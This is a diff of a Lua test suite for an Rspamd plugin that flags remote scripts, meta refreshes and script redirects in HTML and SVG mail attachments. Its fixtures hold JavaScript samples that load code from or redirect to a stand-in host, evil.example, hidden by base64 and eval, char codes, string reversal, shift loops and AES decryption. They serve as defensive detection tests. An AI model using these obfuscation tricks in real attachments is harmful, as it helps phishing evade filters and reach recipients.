@@ -1,5 +1,5 @@
 --[[
-Tests of remote_script.lua and lua_script_search.lua with mocked Rspamd modules: no Rspamd needed.
+Tests of remote_script.lua with mocked Rspamd modules: no Rspamd needed.
 
 Runs with any Lua 5.1-5.5 or LuaJIT:
   luajit custom-remote-script/test/remote_script_test.lua
@@ -97,15 +97,15 @@ package.loaded.lua_util = {
   override_defaults = function(def, new)
     local res = {}
     for k, v in pairs(def) do res[k] = v end
-    for k, v in pairs(new) do res[k] = v end
+    for k, v in pairs(new) do
+      res[k] = type(v) == 'table' and type(def[k]) == 'table' and package.loaded.lua_util.override_defaults(def[k], v) or v
+    end
     return res
   end,
 }
 
-package.loaded.lua_script_search = dofile(TESTS .. '../../shared/lua/lua_script_search.lua')
-
--- Loads the plugin; returns the registered symbol (nil if there is none) and
--- those for meta refresh and script redirects
+-- Loads the plugin; returns the callback (nil if there is none) and the names of
+-- the registered symbols as keys
 local function load_plugin(opts)
   local symbols = {}
   errors = {}
@@ -113,7 +113,9 @@ local function load_plugin(opts)
     get_all_opt = function() return opts end,
     register_symbol = function(_, s)
       symbols[#symbols + 1] = s
-      assert(#symbols == 1 or s.type == 'virtual' and s.parent == 1)
+      assert(#symbols == 1 and s.type == 'prefilter' and s.name == 'REMOTE_SCRIPT_CHECK' or
+        s.type == 'virtual' and s.parent == 1 and not symbols[s.name])
+      symbols[s.name] = s
       return #symbols
     end,
   }
@@ -128,7 +130,7 @@ local function load_plugin(opts)
     chunk = assert(load(src, '@remote_script.lua', 't', ENV))
   end
   chunk()
-  return symbols[1], symbols[2], symbols[3]
+  return symbols[1] and symbols[1].callback, symbols
 end
 
 -- metas: { http-equiv, content } of each meta tag
@@ -178,7 +180,8 @@ end
 -- the addresses added to the links of the message, fifth: what is kept for
 -- gpt_custom
 local function run(specs, opts)
-  local symbol, refresh_symbol, redirect_symbol = load_plugin(opts or {})
+  opts = opts or {}
+  local callback, symbols = load_plugin(opts)
   local parts, texts = {}, {}
   for i, spec in ipairs(specs) do
     parts[i] = make_part(i, spec)
@@ -187,7 +190,7 @@ local function run(specs, opts)
     end
   end
   local results, urls, kept = {}, {}, nil
-  symbol.callback({
+  callback({
     cache_set = function(_, key, value)
       assert(key == 'remote_script_searched' and not kept)
       kept = value
@@ -197,12 +200,14 @@ local function run(specs, opts)
     get_mempool = function() return 'pool' end,
     inject_url = function(_, url) urls[#urls + 1] = url.address end,
     insert_result = function(_, name, weight, options)
-      assert(name == symbol.name or name == refresh_symbol.name or name == redirect_symbol.name)
+      assert(symbols[name] and name ~= 'REMOTE_SCRIPT_CHECK')
       assert(weight == 1.0 and not results[name])
       results[name] = table.concat(options, ' ')
     end,
   })
-  return results[symbol.name] or '-', results[refresh_symbol.name] or '-', results[redirect_symbol.name] or '-',
+  return results[opts.symbol or 'ATTACHMENT_REMOTE_SCRIPT'] or '-',
+    results[opts.redirect_symbol or 'ATTACHMENT_META_REFRESH'] or '-',
+    results[opts.script_redirect_symbol or 'ATTACHMENT_SCRIPT_REDIRECT'] or '-',
     #urls > 0 and table.concat(urls, ' ') or '-', kept
 end
 
@@ -339,16 +344,19 @@ expect('limit of the scan', run({ { scripts = {}, source = string.rep(' ', 200) 
 -- What gpt_custom takes over
 local page = '<script>eval(atob("' .. created .. '"))</script>'
 local function kept_search(specs, opts) return (select(5, run(specs, opts))) end
-local kept = kept_search({ { scripts = {}, source = page }, { svg = { tag = 'svg' }, source = page .. ' ' } })
-expect('search kept: HTML', kept.html1.bytes == #page and kept.html1.max_blobs == 10 and
-  #kept.html1.found.blobs == 1 and kept.html1.found.srcs[1], 'https://hidden.example/x.js')
-expect('search kept: SVG', kept.svg2.bytes == #page + 1 and kept.svg2.max_blobs == 9 and
-  kept.svg2.found.srcs[1], 'https://hidden.example/x.js')
-kept = kept_search({ { scripts = {}, source = page }, { scripts = {}, source = page }, { scripts = {}, source = page } },
-  { max_scan_bytes = #page + 20 })
-expect('search kept: cut and left out files', kept.html1.bytes .. ' ' .. kept.html2.bytes .. ' ' .. tostring(kept.html3),
-  #page .. ' 20 nil')
-expect('search kept: nothing searched', kept_search({}), nil)
+local kept = kept_search({ { scripts = { '//a.example/', 'local.js' }, source = page .. '<script src="//b.example/?a&amp;b">' },
+  { svg = svg(3, 'https://svg.example/a.js'), source = page, page = { 'https://page.example/a.js' } } })
+expect('kept: HTML', table.concat(kept.html1.scripts, ' ') .. #kept.html1.blobs .. tostring(kept.html1.unlisted),
+  '//a.example/ local.js //b.example/?a&b https://hidden.example/x.js1false')
+expect('kept: SVG', table.concat(kept.svg2.scripts, ' ') .. #kept.svg2.blobs .. tostring(kept.svg2.unlisted),
+  'https://svg.example/a.js https://hidden.example/x.js https://page.example/a.js1true')
+kept = kept_search({ { scripts = {}, source = page }, { scripts = { '//a.example/' }, source = page } }, { max_scan_bytes = #page })
+expect('kept: limits reached', #kept.html1.blobs .. #kept.html2.blobs .. kept.html2.scripts[1], '10//a.example/')
+expect('kept: nothing searched', kept_search({}), nil)
+kept = kept_search({ { scripts = {}, source = '<script>location="//a.example/";a.href="//b.example/";a.click();f.submit()</script>' ..
+  '<form action="//c.example/"></form>' } })
+expect('kept: redirects', kept.html1.redirects[1] .. kept.html1.opened[1] .. kept.html1.sent[1],
+  '//a.example///b.example///c.example/')
 
 -- Meta refresh: a symbol of its own, unless HTML_META_REFRESH_URL finds it
 local function redirect(specs, opts)
@@ -518,8 +526,8 @@ expect('unusable address does not stop the check', run({ { scripts = { 'https://
 expect('unusable addresses are left out', injected({ { scripts = { 'https://broken.example/', 'https://bad.example/',
   'https://a.example/' } } }), 'https://a.example/')
 expect('runs before url_redirector and the lists', (function()
-  local s = load_plugin({})
-  return s.type .. ' ' .. tostring(s.priority > 5 and s.priority < 9)
+  local _, symbols = load_plugin({})
+  return symbols[1].type .. ' ' .. tostring(symbols[1].priority > 5 and symbols[1].priority < 9)
 end)(), 'prefilter true')
 
 -- Character codes and items of arrays
@@ -842,11 +850,126 @@ expect('only ignored hosts', run({ { scripts = { 'https://code.jquery.com/j.js' 
   { ignore_hosts = { 'code.jquery.com' } }), '-')
 expect('host limit', run({ { scripts = { '//a.example', '//b.example', '//c.example' } } }, { max_hosts = 2 }),
   'a.example b.example')
-expect('symbol and score', (function()
-  local s, r, sr = load_plugin({ symbol = 'MY_SYMBOL', score = 7, redirect_score = 4, script_redirect_score = 2 })
-  return s.name .. ' ' .. math.floor(s.score) .. ' ' .. r.name .. ' ' .. math.floor(r.score) .. ' ' ..
-    sr.name .. ' ' .. math.floor(sr.score)
-end)(), 'MY_SYMBOL 7 ATTACHMENT_META_REFRESH 4 ATTACHMENT_SCRIPT_REDIRECT 2')
+-- Names and scores of the registered symbols
+local function registered(opts)
+  local _, symbols = load_plugin(opts)
+  local names = {}
+  for i, s in ipairs(symbols) do
+    names[i] = s.name:gsub('^ATTACHMENT_', '') .. (s.score and ' ' .. math.floor(s.score) or '')
+  end
+  return table.concat(names, ', ')
+end
+expect('symbols and scores', registered({ symbol = 'MY_SYMBOL', score = 7, redirect_score = 4, script_redirect_score = 2 }),
+  'REMOTE_SCRIPT_CHECK, MY_SYMBOL 7, META_REFRESH 4, SCRIPT_REDIRECT 2')
+expect('symbols: remote scripts off', registered({ detect = { remote_scripts = false } }),
+  'REMOTE_SCRIPT_CHECK, META_REFRESH 5, SCRIPT_REDIRECT 3')
+expect('symbols: meta refresh off', registered({ detect = { meta_refresh = false } }),
+  'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, SCRIPT_REDIRECT 3')
+expect('symbols: one kind of script redirect left', registered({ detect = { script_redirects = false, submitted_forms = false } }),
+  'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5, SCRIPT_REDIRECT 3')
+expect('symbols: all script redirects off', registered({ detect = { script_redirects = false, clicked_links = false,
+  submitted_forms = false } }), 'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5')
+expect('symbols: add_symbols off', registered({ add_symbols = false }), 'REMOTE_SCRIPT_CHECK')
+
+-- Only the search for gpt_custom
+local all_kinds = { { scripts = { '//a.example/' }, source = refresh .. '<script>location="//b.example/"</script>' },
+  { svg = svg(1) } }
+local function all_results(opts)
+  local a, b, c, urls, found = run(all_kinds, opts)
+  return table.concat({ a, b, c, urls, found.html1.scripts[1], found.html1.redirects[1] }, ' | ')
+end
+expect('add_symbols on', all_results({}), 'a.example embedded | evil.example | b.example | ' ..
+  'https://a.example/ https://evil.example/x https://b.example/ | //a.example/ | //b.example/')
+expect('add_symbols off', all_results({ add_symbols = false }), '- | - | - | ' ..
+  'https://a.example/ https://evil.example/x https://b.example/ | //a.example/ | //b.example/')
+expect('add_symbols and inject_urls off', all_results({ add_symbols = false, inject_urls = false }),
+  '- | - | - | - | //a.example/ | //b.example/')
+
+-- What is searched for: each kind can be turned off without the others
+local kinds = {
+  remote_scripts = { '<script src="https://evil.example/x"></script>', 1 },
+  meta_refresh = { refresh, 2 },
+  script_redirects = { '<script>location="https://evil.example/x"</script>', 3, 'redirects' },
+  clicked_links = { '<script>a.href="https://evil.example/x";a.click()</script>', 3, 'opened' },
+  submitted_forms = { '<form action="https://evil.example/x"></form><script>f.submit()</script>', 3, 'sent' },
+}
+for off in pairs(kinds) do
+  for what, case in pairs(kinds) do
+    for file, spec in pairs({ html1 = { scripts = {}, source = case[1] }, svg1 = { svg = { tag = 'svg' }, source = case[1] } }) do
+      local results = { run({ spec }, { detect = { [off] = false } }) }
+      local wanted = what == off and '-' or 'evil.example'
+      expect(file .. ', ' .. off .. ' off: ' .. what, results[case[2]], wanted)
+      expect(file .. ', ' .. off .. ' off: link of ' .. what, results[4] ~= '-', what ~= off)
+      if case[3] then
+        expect(file .. ', ' .. off .. ' off: kept ' .. what, #results[5][file][case[3]], what == off and 0 or 1)
+      end
+    end
+  end
+end
+expect('remote scripts off: parser, page and embedded SVG', table.concat({ run({ { scripts = { '//a.example/' } },
+  { svg = svg(2, '//b.example/'), page = { '//c.example/' } } }, { detect = { remote_scripts = false } }) }, ' ', 1, 4), '- - - -')
+expect('remote scripts off: nothing kept', #kept_search({ { scripts = { '//a.example/' }, source = page } },
+  { detect = { remote_scripts = false } }).html1.scripts, 0)
+expect('meta refresh off: parser and page', table.concat({ run({ { scripts = {}, metas = { { 'refresh', '0;url=//a.example/' } } },
+  { svg = svg(0), page = {}, page_metas = { { 'refresh', '0;url=//a.example/' } } } }, { detect = { meta_refresh = false } }) },
+  ' ', 1, 4), '- - - -')
+
+-- Ways to hide an address: each can be turned off without the others
+local aes_code = 'var k=CryptoJS.enc.Utf8.parse("0123456789abcdef"),i=CryptoJS.enc.Hex.parse("000102030405060708090a0b0c0d0e0f");' ..
+  'location=CryptoJS.AES.decrypt("dNJNSYYfMpbFp93XNI2N/8gTQ/asjG6qFpNBQ4oa4Ck=",k,{iv:i}).toString(CryptoJS.enc.Utf8)'
+local ways = {
+  { 'plain', 'location="https://evil.example/"' },
+  { 'plain', 'var u="https://evil.example/";location.href=u' },
+  { 'plain', 'location="https://evil.example/?id="+id' },
+  { 'plain', 'location="https://evil.example/?id=".concat(id)' },
+  { 'plain', 'var u="https://evil.example/?id=";u+=id;location=u' },
+  { 'base64', 'eval(atob("' .. b64encode('window.location.href="https://evil.example/";') .. '"))' },
+  { 'base64', 'location=atob("' .. b64encode('https://evil.example/') .. '")' },
+  { 'base64', 'eval(atob(atob("' .. b64encode(b64encode('window.location.href="https://evil.example/";')) .. '")))' },
+  { 'base64', 'frame="data:text/html;base64,' .. b64encode('<script>location="https://evil.example/"</script>') .. '"' },
+  { 'pieces', 'location="https://"+"evil.example/"' },
+  { 'pieces', 'location="https://evil.ex"+"ample/"' },
+  { 'pieces', 'var u="https://";u+="evil.example/";location=u' },
+  { 'pieces', 'location="https://".concat("evil.example/")' },
+  { 'pieces', 'var p="https://";location=p.concat("evil.example/")' },
+  { 'pieces', 'location=["https:","","evil.example",""].join("/")' },
+  { 'pieces', 'var h="evil.example";location=`https://${h}/`' },
+  { 'char_codes', 'location="\\x68\\x74tps://evil.example/"' },
+  { 'char_codes', 'location="\\u0068ttps://evil.example/"' },
+  { 'char_codes', 'location=unescape("https%3A%2F%2Fevil.example%2F")' },
+  { 'char_codes', 'location=String.fromCharCode(' .. ('https://evil.example/'):gsub('.', function(c) return c:byte() .. ',' end)
+    :gsub(',$', '') .. ')' },
+  { 'list_items', 'var p=["x","https://evil.example/"];location=p[1]' },
+  { 'list_items', 'var p=["location","https://evil.example/"];window[p[0]]=p[1]' },
+  { 'reversed', 'location="/elpmaxe.live//:sptth".split("").reverse().join("")' },
+  { 'reversed', 'location=[..."/elpmaxe.live//:sptth"].reverse().join("")' },
+  { 'reversed', 'function r(s){return s.split("").reverse().join("")}location=r("/elpmaxe.live//:sptth")' },
+  { 'loops', 'var s="iuuqt;00fwjm/fybnqmf0",o="";for(var i=0;i<s.length;i++)o+=String.fromCharCode(s.charCodeAt(i)-1);location=o' },
+  { 'loops', 'function f(s){return s.replace("x","evil")}location=f("https://x.example/")' },
+  { 'aes', aes_code },
+}
+for _, off in ipairs({ 'none', 'base64', 'pieces', 'char_codes', 'list_items', 'reversed', 'loops', 'aes' }) do
+  for _, way in ipairs(ways) do
+    -- Functions are needed for AES, and to follow a function that writes text backwards
+    local is_off = way[1] == off or off == 'loops' and (way[1] == 'aes' or way[2]:find('^function') ~= nil)
+    for file, spec in pairs({ HTML = { scripts = {}, source = '<html><script>' .. way[2] .. '</script></html>' },
+      SVG = { svg = { tag = 'svg' }, source = '<svg><script>' .. way[2] .. '</script></svg>' } }) do
+      expect(file .. ', ' .. off .. ' off: ' .. way[2]:sub(1, 70), script_redirect({ spec }, { detect = { [off] = false } }),
+        is_off and '-' or 'evil.example')
+    end
+  end
+end
+local hides = { base64 = false, pieces = false, char_codes = false, list_items = false, reversed = false, loops = false, aes = false }
+for _, way in ipairs(ways) do
+  expect('all ways off: ' .. way[2]:sub(1, 70), script_redirect({ { scripts = {}, source = '<script>' .. way[2] .. '</script>' } },
+    { detect = hides }), way[1] == 'plain' and 'evil.example' or '-')
+end
+expect('base64 off: nothing kept', #kept_search({ { scripts = {}, source = page } }, { detect = { base64 = false } }).html1.blobs, 0)
+expect('unknown name in detect is reported', (function()
+  load_plugin({ detect = { base46 = false } })
+  return #errors
+end)(), 1)
+
 expect('not loaded without configuration', load_plugin(nil), nil)
 expect('broken ignore list is reported', (function()
   load_plugin({ ignore_hosts = 'nonexistent' })
